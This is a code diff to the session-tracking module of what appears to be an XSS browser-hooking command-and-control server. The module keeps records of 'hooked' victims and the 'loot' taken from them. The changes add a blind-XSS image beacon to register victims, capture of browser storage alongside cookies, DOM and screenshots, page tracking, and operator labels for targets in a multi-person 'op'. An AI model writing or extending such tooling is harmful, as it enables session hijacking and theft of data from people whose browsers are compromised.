@@ -19,6 +19,7 @@ const FILE = path.join(DATA_DIR, 'sessions.json');
 const MAX_EVENTS = 1000;
 const MAX_PAGES = 60;                  // mirrored pages kept per session
 const MAX_PAGE_HTML = 2 * 1024 * 1024; // per-page HTML cap
+const MAX_SESSIONS = 500;              // roster ceiling; evict oldest offline first
 
 const sessions = new Map();   // id -> session
 let feed = [];                // [{ level, text, victimId, at }]
@@ -31,7 +32,7 @@ function blankScan() {
            total: 0, done: 0, last: null, mode: '', target: '', startedAt: 0, endedAt: 0, summary: null };
 }
 function blankCapture() {
-  return { meta: null, cookies: [], dom: null, screenshot: null, shotDims: '', info: [], running: true, at: now() };
+  return { meta: null, cookies: [], dom: null, screenshot: null, shotDims: '', storage: null, info: [], running: true, at: now() };
 }
 
 function load() {
@@ -65,14 +66,60 @@ function get(id) { return sessions.get(id); }
 function upsert(id, fp, at) {
   let s = sessions.get(id);
   if (!s) {
-    s = { id, fp, hookedAt: at, lastSeen: at, online: true, activeModule: null,
-          capture: null, loot: [], scan: null, pages: [] };
+    s = { id, fp, hookedAt: at, lastSeen: at, online: true, beaconOnly: false, label: null,
+          activeModule: null, capture: null, loot: [], scan: null, pages: [] };
     sessions.set(id, s);
+    evictIfFull(id);
   } else {
     s.fp = fp; s.lastSeen = at; s.online = true;
+    s.beaconOnly = false;               // a live socket has attached
   }
   scheduleSave();
   return s;
+}
+// Cap the roster: evict the oldest OFFLINE session when a new one lands, so a
+// long-lived instance stays bounded (loot of live sessions is never touched).
+function evictIfFull(keepId) {
+  while (sessions.size > MAX_SESSIONS) {
+    let oldest = null;
+    for (const s of sessions.values()) {
+      if (s.online || s.id === keepId) continue;
+      if (!oldest || s.lastSeen < oldest.lastSeen) oldest = s;
+    }
+    if (!oldest) break;
+    sessions.delete(oldest.id);
+  }
+}
+// Beacon hit: the hook's one-shot <img> GET (blind-XSS "it fired" proof that
+// works even when the victim's network blocks the WebSocket). Creates the
+// session as beacon-only/offline, or refreshes the fingerprint of an existing
+// one (merge, not clobber — a prior WS registration may hold richer fields).
+function beacon(id, fp, at) {
+  let s = sessions.get(id);
+  const isNew = !s;
+  if (!s) {
+    s = { id, fp: {}, hookedAt: at, lastSeen: at, online: false, beaconOnly: true,
+          activeModule: null, capture: null, loot: [], scan: null, pages: [], label: null };
+    sessions.set(id, s);
+  }
+  for (const k of Object.keys(fp)) if (fp[k] !== undefined && fp[k] !== '') s.fp[k] = fp[k];
+  s.lastSeen = at;
+  if (isNew) evictIfFull(id);
+  scheduleSave();
+  return isNew;
+}
+// SPA navigation: the URL changed without a reload; refresh where-it-fired.
+function pageUpdate(id, page, title) {
+  const s = sessions.get(id); if (!s) return;
+  if (page) s.fp.page = page;
+  if (title) s.fp.title = title;
+  scheduleSave();
+}
+// Operator-assigned name so a 30-person op reads as "m.chen", not "9f3ab21c".
+function setLabel(id, label) {
+  const s = sessions.get(id); if (!s) return;
+  s.label = label || null;
+  scheduleSave();
 }
 function touch(id, at) { const s = sessions.get(id); if (s) { s.lastSeen = at; scheduleSave(); } }
 function setOnline(id, online, at) {
@@ -94,6 +141,7 @@ function captureResult(id, r) {
   else if (r.kind === 'cookies') c.cookies = r.cookies || [];
   else if (r.kind === 'dom') c.dom = { length: r.length, truncated: r.truncated, html: r.html };
   else if (r.kind === 'screenshot') { c.screenshot = r.dataUrl; c.shotDims = (r.w && r.h) ? (r.w + '×' + r.h) : ''; }
+  else if (r.kind === 'storage') c.storage = Array.isArray(r.stores) ? r.stores : [];
   else if (r.kind === 'info') c.info.push(r.text);
   scheduleSave();
 }
@@ -178,7 +226,8 @@ function addEvent(level, text, victimId, at) {
 
 function summary(s) {
   return { id: s.id, fp: s.fp, online: s.online, hookedAt: s.hookedAt,
-           lastSeen: s.lastSeen, activeModule: s.activeModule || null };
+           lastSeen: s.lastSeen, activeModule: s.activeModule || null,
+           label: s.label || null, beaconOnly: !!s.beaconOnly };
 }
 function roster() { return [...sessions.values()].filter(s => !s.hidden).map(summary); }
 
@@ -199,6 +248,7 @@ function snapshot() {
 
 module.exports = {
   load, flush, get, upsert, touch, setOnline, setActiveModule, setHidden, remove,
+  beacon, pageUpdate, setLabel,
   captureResult, captureDone, scanResult, scanDone, reconResult, reconDone, addLoot, addPage, addEvent,
   roster, snapshot
 };
